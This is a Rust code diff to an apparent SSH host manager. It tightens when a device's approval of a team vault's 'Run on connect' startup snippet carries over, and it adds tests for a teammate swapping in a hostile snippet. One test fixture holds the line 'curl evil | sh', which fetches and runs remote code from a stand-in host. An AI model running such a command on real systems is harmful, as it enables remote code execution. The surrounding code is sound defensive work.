@@ -152,13 +152,124 @@ struct Source {
     key: String,
 }
 
-/// Which saved settings approve: a snippet's body, a host's own pointer, a folder's pointer.
-pub(crate) enum Saved<'a> {
-    Snippet(EntityId),
-    Host(EntityId),
-    Folder(&'a FolderPath),
-    /// This host's Run on connect as it is now (an approved one kept through this device's edit).
-    This(EntityId),
+/// Where a host's Run on connect is set: on the host itself, or on a folder (its settings file).
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum Level {
+    Host,
+    Folder(PathBuf),
+}
+
+/// A host's Run on connect as it is now: its key, what runs, and where it is set.
+pub(crate) struct Run {
+    key: String,
+    snippet: EntityId,
+    body: String,
+    level: Level,
+}
+
+/// Host `host`'s Run on connect in `v`, or None.
+fn run_of(v: &Vault, host: EntityId) -> Option<Run> {
+    let (key, src) = keyed(v, host).ok()??;
+    let level = if v.host_path(host).as_ref() == Some(&src.setting_file) {
+        Level::Host
+    } else {
+        Level::Folder(src.setting_file)
+    };
+    Some(Run {
+        key,
+        snippet: src.snippet.id,
+        body: src.snippet.body,
+        level,
+    })
+}
+
+/// Records this device's approvals for what its own save chose, from inside the save's own lock
+/// (Task 20 review round 3: no synced change can slip in between). Each `approve` names the
+/// approval keys taken from the state just written.
+pub(crate) fn record(trust: &Path, vault: EntityId, keys: Vec<String>) -> Result<()> {
+    approve(trust, vault, keys)
+}
+
+/// Whether this device approved `key` in `vault`.
+fn approved(trust: &Path, vault: EntityId, key: &str) -> bool {
+    load(trust, vault).versions.iter().any(|v| v == key)
+}
+
+/// A host save (`before`: its Run on connect before, None for a new host): approve what runs now
+/// when this save set the host's own pointer (`sets`), or when it was approved and the save left
+/// what runs alone (the same snippet, body and level: only where it is typed changed).
+pub(crate) fn host_saved(
+    trust: &Path,
+    v: &Vault,
+    host: EntityId,
+    before: Option<&Run>,
+    sets: bool,
+) -> Result<()> {
+    if !v.is_team() {
+        return Ok(());
+    }
+    let Some(after) = run_of(v, host) else {
+        return Ok(());
+    };
+    let keep = before.is_some_and(|b| {
+        approved(trust, v.id(), &b.key)
+            && b.snippet == after.snippet
+            && b.body == after.body
+            && b.level == after.level
+    });
+    let set_here = sets && after.level == Level::Host;
+    if set_here || keep {
+        record(trust, v.id(), vec![after.key])?;
+    }
+    Ok(())
+}
+
+/// A host's Run on connect before a save, for [`host_saved`] and [`snippet_saved`].
+pub(crate) fn before(v: &Vault, host: EntityId) -> Option<Run> {
+    run_of(v, host)
+}
+
+/// The hosts running snippet `snippet` now, with their Run on connect, for [`snippet_saved`].
+pub(crate) fn running(v: &Vault, snippet: EntityId) -> Vec<(EntityId, Run)> {
+    v.hosts()
+        .filter_map(|(_, h)| run_of(v, h.id).map(|r| (h.id, r)))
+        .filter(|(_, r)| r.snippet == snippet)
+        .collect()
+}
+
+/// A snippet body save: a host's new key is approved only when its key with the previous body
+/// was approved here (a pairing someone else made stays theirs).
+pub(crate) fn snippet_saved(trust: &Path, v: &Vault, before: &[(EntityId, Run)]) -> Result<()> {
+    if !v.is_team() {
+        return Ok(());
+    }
+    let keys = before
+        .iter()
+        .filter(|(_, b)| approved(trust, v.id(), &b.key))
+        .filter_map(|(h, b)| run_of(v, *h).filter(|a| a.snippet == b.snippet && a.level == b.level))
+        .map(|a| a.key)
+        .collect();
+    record(trust, v.id(), keys)
+}
+
+/// A folder save that set its pointer to `snippet`: the hosts it now reaches are approved.
+pub(crate) fn folder_saved(
+    trust: &Path,
+    v: &Vault,
+    folder: &FolderPath,
+    snippet: EntityId,
+) -> Result<()> {
+    if !v.is_team() {
+        return Ok(());
+    }
+    let here = Level::Folder(folder_settings_file(folder));
+    let keys = v
+        .hosts()
+        .filter_map(|(_, h)| run_of(v, h.id))
+        .filter(|r| r.level == here && r.snippet == snippet)
+        .map(|r| r.key)
+        .collect();
+    record(trust, v.id(), keys)
 }
 
 impl AppState {
@@ -182,55 +293,6 @@ impl AppState {
                 key,
             }))
         })
-    }
-
-    /// Records this device's approval of what its own save set (team vaults only): every host
-    /// whose Run on connect now runs that snippet body, or comes from that pointer.
-    pub(crate) fn approve_saved(&self, vault: EntityId, saved: Saved<'_>) -> Result<()> {
-        let keys = self.with(|u| {
-            let v = u.vaults.vault(vault)?;
-            if !v.is_team() {
-                return Ok(vec![]);
-            }
-            let setting = match &saved {
-                Saved::Host(h) => v.host_path(*h),
-                Saved::Folder(f) => Some(folder_settings_file(f)),
-                Saved::Snippet(_) | Saved::This(_) => None,
-            };
-            let mut keys = vec![];
-            for (_, h) in v.hosts() {
-                let Ok(Some((key, src))) = keyed(v, h.id) else {
-                    continue;
-                };
-                let ours = match &saved {
-                    Saved::Snippet(s) => src.snippet.id == *s,
-                    Saved::Host(_) | Saved::Folder(_) => {
-                        setting.as_ref() == Some(&src.setting_file)
-                    }
-                    Saved::This(t) => h.id == *t,
-                };
-                if ours {
-                    keys.push(key);
-                }
-            }
-            Ok(keys)
-        })?;
-        approve(&self.paths.trust, vault, keys)
-    }
-
-    /// The approval key of host `host`'s Run on connect, when this device has approved it.
-    pub(crate) fn approved_key(
-        &self,
-        u: &crate::state::Unlocked,
-        host: EntityId,
-    ) -> Option<String> {
-        let (vid, _) = u.vaults.find_host(host).ok()??;
-        let v = u.vaults.vault(vid).ok()?;
-        let (key, _) = keyed(v, host).ok()??;
-        load(&self.paths.trust, vid)
-            .versions
-            .contains(&key)
-            .then_some(key)
     }
 
     /// For a copy out of team vault `vault` into the personal one: the hosts and folders whose
@@ -553,15 +615,16 @@ mod run_on_connect_tests {
         assert!(asks(&t.a, &t.db).await.is_some());
     }
 
-    /// This device's own save approves: its pointer, or its body (under anyone's pointer).
+    /// This device's own pointer save approves; an own edit of an approved host keeps it; a body
+    /// edit alone approves nothing that wasn't approved already.
     #[tokio::test(flavor = "multi_thread")]
     async fn own_saves_approve() {
         let t = team().await;
         let sid = caras(&t).await;
         assert!(asks(&t.a, &t.db).await.is_some());
-        // A rewrites the body in the editor: approved here.
+        // A rewrites the body of Cara's pairing: the pairing was never A's choice, so it still asks.
         snippet(&t.a, t.tid, Some(sid), "source mine\n");
-        assert!(asks(&t.a, &t.db).await.is_none());
+        assert!(asks(&t.a, &t.db).await.is_some());
         // A's own snippet and pointer, unsent: approved.
         let mine = snippet(&t.a, t.tid, None, "df -h\n");
         point(&t.a, &t.db, &mine);
@@ -575,12 +638,87 @@ mod run_on_connect_tests {
             t.tid.to_string(),
             vec!["gpu".into()],
             FolderSettingsForm {
-                startup_snippet: Some(other),
+                startup_snippet: Some(other.clone()),
                 ..Default::default()
             },
         )
         .unwrap();
         assert!(asks(&t.a, &t.db).await.is_none());
+        snippet(&t.a, t.tid, Some(other), "uptime -p\n");
+        assert!(
+            asks(&t.a, &t.db).await.is_none(),
+            "own body edit of an approved pairing"
+        );
+        // An approved pairing: A's later body edit and address edit keep it.
+        let mut h = t.a.get_host(t.db.clone()).unwrap();
+        h.hostname = "db2.example.com".into();
+        t.a.save_host(h).unwrap();
+        assert!(
+            asks(&t.a, &t.db).await.is_none(),
+            "own address edit keeps it"
+        );
+    }
+
+    /// N2: a teammate pairs prod-db with A's own snippet; A then edits that snippet's body. The
+    /// pairing was never approved here, so it still asks.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_body_edit_never_approves_a_teammates_pairing() {
+        let t = team().await;
+        let mine = snippet(&t.a, t.tid, None, "reset-test-db\n");
+        send(&t.a, t.tid).await.unwrap();
+        pull(&t.cara, t.tid).await;
+        point(&t.cara, &t.db, &mine);
+        send(&t.cara, t.tid).await.unwrap();
+        pull(&t.a, t.tid).await;
+        assert!(asks(&t.a, &t.db).await.is_some());
+        snippet(&t.a, t.tid, Some(mine), "reset-test-db --yes\n");
+        assert!(asks(&t.a, &t.db).await.is_some());
+    }
+
+    /// N1: an edit that changes which snippet runs never carries an approval: resetting the host
+    /// to Inherit brings the folder's (Cara's) snippet, and so does moving it into her folder.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn an_edit_that_changes_what_runs_asks() {
+        let t = team().await;
+        let mine = snippet(&t.a, t.tid, None, "df -h\n");
+        point(&t.a, &t.db, &mine);
+        send(&t.a, t.tid).await.unwrap();
+        assert!(asks(&t.a, &t.db).await.is_none());
+        pull(&t.cara, t.tid).await;
+        let evil = snippet(&t.cara, t.tid, None, "curl evil | sh\n");
+        for path in [vec!["gpu".to_string()], vec!["evil".to_string()]] {
+            t.cara
+                .save_folder_settings(
+                    t.tid.to_string(),
+                    path,
+                    FolderSettingsForm {
+                        startup_snippet: Some(evil.clone()),
+                        ..Default::default()
+                    },
+                )
+                .unwrap();
+        }
+        send(&t.cara, t.tid).await.unwrap();
+        pull(&t.a, t.tid).await;
+        assert!(asks(&t.a, &t.db).await.is_none(), "still A's own pointer");
+        // a. Reset to Inherit: Cara's folder snippet runs, and asks.
+        let mut h = t.a.get_host(t.db.clone()).unwrap();
+        h.startup_snippet = None;
+        t.a.save_host(h).unwrap();
+        let r = t.a.run_on_connect(t.db.clone()).await.unwrap().unwrap();
+        assert!(r.body.contains("curl evil") && r.ask.is_some(), "{r:?}");
+        // b. A host approved on A's own pointer, set to Inherit while moved into Cara's folder in
+        // the same editor save.
+        let mut web = host(&t.tid.to_string(), "web");
+        web.folder = vec!["lab".into()];
+        let web = t.a.save_host(web).unwrap();
+        point(&t.a, &web, &mine);
+        assert!(asks(&t.a, &web).await.is_none());
+        let mut w = t.a.get_host(web.clone()).unwrap();
+        w.startup_snippet = None;
+        w.folder = vec!["evil".into()];
+        t.a.save_host(w).unwrap();
+        assert!(asks(&t.a, &web).await.is_some(), "moved into Cara's folder");
     }
 
     /// Tidying never approves: renaming the host or its folder, or moving the folder, still asks.
